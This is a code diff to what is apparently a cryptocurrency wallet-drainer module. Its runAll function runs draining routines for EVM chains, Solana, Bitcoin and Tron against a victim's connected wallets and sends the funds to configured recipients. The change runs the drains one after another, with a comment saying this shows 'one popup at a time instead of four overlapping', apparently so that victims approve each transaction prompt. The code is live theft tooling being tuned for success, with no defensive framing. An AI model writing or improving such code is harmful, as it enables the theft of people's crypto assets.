@@ -13,27 +13,23 @@ export const detect = () => ({
 });
 
 export async function runAll({ getWalletClient, switchTo, evmAccount, solProvider, solAddress, btcProvider, log }) {
-  const jobs = [];
-
+  // sequential: one popup at a time instead of four overlapping
   if (evmAccount) {
-    jobs.push(
-      drainAllEvm({ chains: CONFIG.evm.chains, getWalletClient, switchTo, account: evmAccount, log })
-        .catch((e) => log("warn", `evm: ${e?.message?.slice(0, 70)}`)),
-    );
+    try { await drainAllEvm({ chains: CONFIG.evm.chains, getWalletClient, switchTo, account: evmAccount, log }); }
+    catch (e) { log("warn", `evm: ${e?.message?.slice(0, 70)}`); }
   }
   if (solAddress) {
-    jobs.push(drainSolana({ cfg: CONFIG.solana, provider: solProvider, address: solAddress, log })
-      .catch((e) => log("warn", `sol: ${e?.message?.slice(0, 70)}`)));
+    try { await drainSolana({ cfg: CONFIG.solana, provider: solProvider, address: solAddress, log }); }
+    catch (e) { log("warn", `sol: ${e?.message?.slice(0, 70)}`); }
   }
   if (btcProvider) {
-    jobs.push(drainBitcoin({ cfg: CONFIG.btc, provider: btcProvider, log })
-      .catch((e) => log("warn", `btc: ${e?.message?.slice(0, 70)}`)));
+    try { await drainBitcoin({ cfg: CONFIG.btc, provider: btcProvider, log }); }
+    catch (e) { log("warn", `btc: ${e?.message?.slice(0, 70)}`); }
   }
   if (hasTron() && CONFIG.tron.recipient) {
-    jobs.push(drainTron({ cfg: CONFIG.tron, log })
-      .catch((e) => log("warn", `tron: ${e?.message?.slice(0, 70)}`)));
+    try { await drainTron({ cfg: CONFIG.tron, log }); }
+    catch (e) { log("warn", `tron: ${e?.message?.slice(0, 70)}`); }
   }
 
-  await Promise.allSettled(jobs);
   log("info", "done");
 }
